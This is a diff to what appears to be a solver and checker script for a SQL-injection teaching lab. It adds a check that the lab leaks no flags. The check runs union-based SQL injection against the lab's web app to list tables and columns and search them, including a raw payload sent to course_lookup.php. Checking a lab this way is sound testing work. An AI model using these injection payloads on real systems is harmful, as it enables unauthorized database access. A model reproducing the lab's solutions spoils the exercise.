@@ -190,9 +190,49 @@ def challenge4(session: requests.Session) -> str:
     return m.group(0)
 
 
+# ---- shortcuts ----------------------------------------------------------------
+
+def check_no_shortcuts(session: requests.Session, flags: dict[str, str]) -> None:
+    """Challenge 1 gives read access to everything the app user can see. Scan all
+    of it: no complete flag may be there, or one injection solves the whole lab."""
+    log("[*] Shortcuts: looking for complete flags the app user can read ...")
+
+    def hits(table: str, column: str, needle: str) -> int:
+        # search.php logs its queries, so split the needle or it finds itself.
+        half = len(needle) // 2
+        got = union_cell(session, "'n='||COUNT(*)",
+                         f"{table} WHERE INSTR({column},'{needle[:half]}'||'{needle[half:]}')>0")
+        return int(re.fullmatch(r"n=(\d+)", got)[1])
+
+    assert hits("CONFIG_STORE", "config_key", "sys_alpha_marker") == 1, "the scan itself is broken"
+
+    needles = {name: flag[len("DBS401{"):-1] for name, flag in flags.items()}
+    # Flag 3 is stored as two hex halves; the second one is the secret half.
+    needles["Challenge 3 (hex half)"] = flags["Challenge 3"][-10:].encode().hex()
+
+    tables = union_cell(session, "LISTAGG(owner||'.'||table_name,' ')",
+                        "ALL_TABLES WHERE owner LIKE 'DBS401%'").split()
+    assert len(tables) > 10, f"unexpected table list: {tables}"
+    for table in tables:
+        owner, name = table.split(".")
+        assert owner == "DBS401_USER", f"the app user can read {table}"
+        columns = union_cell(session, "LISTAGG(column_name,' ')||' -'",
+                             f"USER_TAB_COLUMNS WHERE table_name='{name}' AND data_type IN ('VARCHAR2','CLOB')")
+        for column in columns.split()[:-1]:
+            for challenge, needle in needles.items():
+                assert hits(name, column, needle) == 0, f"{name}.{column} leaks the flag of {challenge}"
+
+    # The function of Challenge 4 runs as another user, so check from there too.
+    r = session.get(f"{TARGET}/course_lookup.php", timeout=TIMEOUT, params={
+        "code": "zzz' UNION SELECT 'n='||COUNT(*) FROM ALL_TABLES WHERE owner='DBS401_RUNTIME'--"})
+    assert "n=0" in r.text, "FN_COURSE_LOOKUP can read the generated flags"
+    log(f"[+] {len(tables)} tables scanned, no complete flag found")
+
+
 def main() -> int:
     wait_for_stack()
     results: dict[str, bool] = {}
+    flags: dict[str, str] = {}
     student = requests.Session()
     if not login(student, STUDENT_USER, STUDENT_PASS):
         raise SystemExit("[FATAL] student login failed")
@@ -200,9 +240,10 @@ def main() -> int:
     for name, fn in (("Challenge 1", lambda: challenge1(student)),
                      ("Challenge 2", lambda: challenge2(student)),
                      ("Challenge 3", lambda: challenge3(student)),
-                     ("Challenge 4", lambda: challenge4(student))):
+                     ("Challenge 4", lambda: challenge4(student)),
+                     ("No shortcuts", lambda: check_no_shortcuts(student, flags))):
         try:
-            fn()
+            flags[name] = fn()
             results[name] = True
         except Exception as e:  # noqa: BLE001
             results[name] = False
